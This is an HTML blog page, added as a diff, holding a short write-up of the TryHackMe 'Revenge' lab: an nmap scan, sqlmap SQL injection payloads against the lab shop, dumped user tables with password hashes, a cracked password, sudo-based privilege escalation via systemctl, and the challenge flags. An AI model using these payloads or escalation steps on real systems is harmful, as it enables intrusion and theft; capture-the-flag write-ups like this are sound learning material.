@@ -1,0 +1,173 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta http-equiv="Content-Security-Policy" content="default-src 'none'; script-src 'self' 'sha256-8DJJxFW8vN505eliIh+lSgPrsxBI8LYjuzcUYhM4Ddo=' 'sha256-NiwUcjGIFV/7EkCVL7j9bT/rl8+fpzqnzoewwWeQcUc='; style-src 'self' 'unsafe-inline'; img-src 'self'; font-src 'self'; media-src 'self'; connect-src 'self'; base-uri 'none'; form-action 'none'; object-src 'none'; upgrade-insecure-requests">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>A quick easy writeup for Revenge box in tryhackme | Go Charan Kilaru</title>
+  <meta name="description" content="Revenge write up from try hack me.">
+  <link rel="icon" type="image/svg+xml" href="/favicon.svg">
+  <link rel="canonical" href="https://5h4rk.me/writing/revenge-writeup/">
+  <meta property="og:title" content="A quick easy writeup for Revenge box in tryhackme | Go Charan Kilaru">
+  <meta property="og:description" content="Revenge write up from try hack me.">
+  <meta property="og:type" content="article">
+  <meta property="og:url" content="https://5h4rk.me/writing/revenge-writeup/">
+  <meta property="og:image" content="https://5h4rk.me/assets/img/hero-poster.jpg">
+  <meta property="og:site_name" content="Go Charan Kilaru">
+  <meta name="twitter:card" content="summary_large_image">
+  <script>
+    // Resolve theme before first paint: stored choice wins, then OS preference.
+    (function () {
+      try {
+        var t = localStorage.getItem('theme');
+        if (!t) t = matchMedia('(prefers-color-scheme: dark)').matches ? 'dark' : 'light';
+        if (t === 'dark') document.documentElement.dataset.theme = 'dark';
+      } catch (e) {}
+    })();
+  </script>
+  <link rel="stylesheet" href="/assets/fonts/fonts.css">
+  <link rel="stylesheet" href="/assets/css/main.css">
+</head>
+<body>
+
+<div class="nav-wrap">
+  <nav class="nav" aria-label="Main">
+    <a class="nav__brand" href="/">Go Charan Kilaru</a>
+    <a class="nav__link" href="/projects/">Projects</a>
+    <a class="nav__link" href="/about/">About</a>
+    <a class="nav__link" href="/resume/">Resume</a>
+    <a class="nav__link" href="/writing/">Writing</a>
+    <a class="nav__cta" href="/contact/">Contact</a>
+    <button class="theme-toggle" type="button" aria-label="Toggle dark mode" aria-pressed="false">
+      <svg class="icon-moon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><path d="M21 12.79A9 9 0 1 1 11.21 3 7 7 0 0 0 21 12.79z"/></svg>
+      <svg class="icon-sun" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" aria-hidden="true"><circle cx="12" cy="12" r="4"/><line x1="12" y1="1" x2="12" y2="3"/><line x1="12" y1="21" x2="12" y2="23"/><line x1="4.22" y1="4.22" x2="5.64" y2="5.64"/><line x1="18.36" y1="18.36" x2="19.78" y2="19.78"/><line x1="1" y1="12" x2="3" y2="12"/><line x1="21" y1="12" x2="23" y2="12"/><line x1="4.22" y1="19.78" x2="5.64" y2="18.36"/><line x1="18.36" y1="5.64" x2="19.78" y2="4.22"/></svg>
+    </button>
+  </nav>
+</div>
+
+<main>
+
+  <header class="hero" style="padding-bottom: 0;">
+    <div class="container">
+      <article class="post-header stack-16">
+        <p class="eyebrow">thm · <time datetime="2021-08-02">August 2, 2021</time></p>
+        <h1 style="font-size: var(--text-heading-lg); letter-spacing: var(--tracking-heading-lg);">A quick easy writeup for Revenge box in tryhackme</h1>
+        <p class="lead">Revenge write up from try hack me.</p>
+      </article>
+      <figure class="post-hero"><img src="/assets/img/blog/revenge.png" alt="A quick easy writeup for Revenge box in tryhackme"></figure>
+    </div>
+  </header>
+
+  <section class="section">
+    <div class="container">
+      <div class="prose">
+<h3 id="intro">INTRO</h3>
+<pre><code>type :- linux
+IP:- 10.10.24.220</code></pre>
+<h3 id="enumration">Enumration</h3>
+<p>NMAP</p>
+<pre><code>Starting Nmap 7.91 ( https://nmap.org ) at 2021-08-02 07:53 IST
+Nmap scan report for 10.10.24.220
+Host is up (0.18s latency).
+Not shown: 998 closed ports
+PORT   STATE SERVICE VERSION
+22/tcp open  ssh     OpenSSH 7.6p1 Ubuntu 4ubuntu0.3 (Ubuntu Linux; protocol 2.0)
+| ssh-hostkey:
+|   2048 72:53:b7:7a:eb:ab:22:70:1c:f7:3c:7a:c7:76:d9:89 (RSA)
+|   256 43:77:00:fb:da:42:02:58:52:12:7d:cd:4e:52:4f:c3 (ECDSA)
+|_  256 2b:57:13:7c:c8:4f:1d:c2:68:67:28:3f:8e:39:30:ab (ED25519)
+80/tcp open  http    nginx 1.14.0 (Ubuntu)
+|_http-server-header: nginx/1.14.0 (Ubuntu)
+|_http-title: Home | Rubber Ducky Inc.
+Service Info: OS: Linux; CPE: cpe:/o:linux:linux_kernel
+
+Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
+Nmap done: 1 IP address (1 host up) scanned in 35.17 seconds</code></pre>
+<h2 id="sql-injection-in-httprubberduckyincorgproducts1">SQL Injection in <a href="http://rubberduckyinc.org/products/1">http://rubberduckyinc.org/products/1</a>.</h2>
+<pre><code>Found DATABASE:-  duckyinc </code></pre>
+<pre><code>sqlmap identified the following injection point(s) with a total of 147 HTTP(s) requests:
+---
+Parameter: #1* (URI)
+    Type: boolean-based blind
+    Title: AND boolean-based blind - WHERE or HAVING clause
+    Payload: http://rubberduckyinc.org:80/products/1 AND 1041=1041
+
+    Type: time-based blind
+    Title: MySQL &gt;= 5.0.12 AND time-based blind (query SLEEP)
+    Payload: http://rubberduckyinc.org:80/products/1 AND (SELECT 1782 FROM (SELECT(SLEEP(5)))rtJr)
+
+    Type: UNION query
+    Title: Generic UNION query (NULL) - 8 columns
+    Payload: http://rubberduckyinc.org:80/products/-1391 UNION ALL SELECT 16,16,16,16,16,CONCAT(0x71717a7171,0x505563506578634275485a434671596d45655647766f4d4f5057736a4d6d53497a47624a7446506b,0x716a627671),16,16-- -
+---
+</code></pre>
+<p>enumrating further SQL</p>
+<p>Tables found in database:-</p>
+<pre><code>&#39;product&#39;
+&#39;system_user&#39;
+&#39;user&#39;</code></pre>
+<p>from table system_user we found:-</p>
+<pre><code>+----+----------------------+--------------+--------------------------------------------------------------+
+| id | email                | username     | _password                                                    |
++----+----------------------+--------------+--------------------------------------------------------------+
+| 1  | sadmin@duckyinc.org  | server-admin | $2a$08$GPh7KZcK2kNIQEm5byBj1umCQ79xP.zQe19hPoG/w2GoebUtPfT8a |
+| 2  | kmotley@duckyinc.org | kmotley      | $2a$12$LEENY/LWOfyxyCBUlfX8Mu8viV9mGUse97L8x.4L66e9xwzzHfsQa |
+| 3  | dhughes@duckyinc.org | dhughes      | $2a$12$22xS/uDxuIsPqrRcxtVmi.GR2/xh0xITGdHuubRF4Iilg5ENAFlcK |
++----+----------------------+--------------+--------------------------------------------------------------+
+</code></pre>
+<p>from table users:-</p>
+<pre><code>+----+---------------------------------+------------------+----------+----------------------------+--------------------------------------------------------------+
+| id | email                           | company          | username | credit_card                | _password                                                    |
++----+---------------------------------+------------------+----------+----------------------------+--------------------------------------------------------------+
+| 1  | sales@fakeinc.org               | Fake Inc         | jhenry   | 4338736490565706           | $2a$12$dAV7fq4KIUyUEOALi8P2dOuXRj5ptOoeRtYLHS85vd/SBDv.tYXOa |
+| 2  | accountspayable@ecorp.org       | Evil Corp        | smonroe  | 355219744086163            | $2a$12$6KhFSANS9cF6riOw5C66nerchvkU9AHLVk7I8fKmBkh6P/rPGmanm |
+| 3  | accounts.payable@mcdoonalds.org | McDoonalds Inc   | dross    | 349789518019219            | $2a$12$9VmMpa8FufYHT1KNvjB1HuQm9LF8EX.KkDwh9VRDb5hMk3eXNRC4C |
+| 4  | sales@ABC.com                   | ABC Corp         | ngross   | 4499108649937274           | $2a$12$LMWOgC37PCtG7BrcbZpddOGquZPyrRBo5XjQUIVVAlIKFHMysV9EO |
+| 5  | sales@threebelow.com            | Three Below      | jlawlor  | 4563593127115348           | $2a$12$hEg5iGFZSsec643AOjV5zellkzprMQxgdh1grCW3SMG9qV9CKzyRu |
+| 6  | ap@krasco.org                   | Krasco Org       | mandrews | thm{br3ak1ng_4nd_3nt3r1ng} | $2a$12$reNFrUWe4taGXZNdHAhRme6UR2uX..t/XCR6UnzTK6sh1UhREd1rC |
+| 7  | payable@wallyworld.com          | Wally World Corp | dgorman  | 4905698211632780           | $2a$12$8IlMgC9UoN0mUmdrS3b3KO0gLexfZ1WvA86San/YRODIbC8UGinNm |
+| 8  | payables@orlando.gov            | Orlando City     | mbutts   | 4690248976187759           | $2a$12$dmdKBc/0yxD9h81ziGHW4e5cYhsAiU4nCADuN0tCE8PaEv51oHWbS |
+| 9  | sales@dollatwee.com             | Dolla Twee       | hmontana | 375019041714434            | $2a$12$q6Ba.wuGpch1SnZvEJ1JDethQaMwUyTHkR0pNtyTW6anur.3.0cem |
+| 10 | sales@ofamdollar                | O!  Fam Dollar   | csmith   | 364774395134471            | $2a$12$gxC7HlIWxMKTLGexTq8cn.nNnUaYKUpI91QaqQ/E29vtwlwyvXe36 |
++----+---------------------------------+------------------+----------+----------------------------+--------------------------------------------------------------+
+</code></pre>
+<h2 id="flag-1---thmbr3ak1ng_4nd_3nt3r1ng">flag 1 :- <code>thm{br3ak1ng_4nd_3nt3r1ng}</code></h2>
+<p>lets start cracking the hashes from system data base using john</p>
+<p>found password <code>inuyasha</code> with this password I was able to get user shell</p>
+<h2 id="flag-2--thm4lm0st_th3re">flag 2:- <code>thm{4lm0st_th3re}</code></h2>
+<h1 id="privilage-escalation">Privilage escalation</h1>
+<p>sudo -l</p>
+<pre><code>server-admin@duckyinc:~$ sudo -l
+[sudo] password for server-admin:
+Matching Defaults entries for server-admin on duckyinc:
+    env_reset, mail_badpass, secure_path=/usr/local/sbin\:/usr/local/bin\:/usr/sbin\:/usr/bin\:/sbin\:/bin\:/snap/bin
+
+User server-admin may run the following commands on duckyinc:
+    (root) /bin/systemctl start duckyinc.service, /bin/systemctl enable duckyinc.service, /bin/systemctl restart
+        duckyinc.service, /bin/systemctl daemon-reload, sudoedit /etc/systemd/system/duckyinc.service
+</code></pre>
+<p>refernce :- <a href="https://gtfobins.github.io/gtfobins/systemctl/#sudo">https://gtfobins.github.io/gtfobins/systemctl/#sudo</a></p>
+<h2 id="flag-3---thmm1ss10n_acc0mpl1sh3d">flag 3 :- <code>thm{m1ss10n_acc0mpl1sh3d}</code></h2>
+
+      </div>
+      <p style="margin-top: var(--spacing-48);"><a class="link-arrow" href="/writing/">Back to writing</a></p>
+    </div>
+  </section>
+
+</main>
+
+<footer class="footer">
+  <div class="container">
+    <p class="footer__statement">Looking for a security engineer who can review the code, attack the product, and automate the fix? <a href="mailto:kilaru.gocharan@gmail.com">kilaru.gocharan@gmail.com</a></p>
+    <div class="footer__links">
+      <a href="https://www.linkedin.com/in/gocharan/">LinkedIn</a>
+      <a href="https://github.com/5h4rk-lab">GitHub</a>
+      <a href="/writing/">Writing</a>
+    </div>
+    <p class="footer__meta">Go Charan Kilaru — Security Engineer · Delaware, USA</p>
+  </div>
+</footer>
+
+<script src="/assets/js/main.js"></script>
+</body>
+</html>
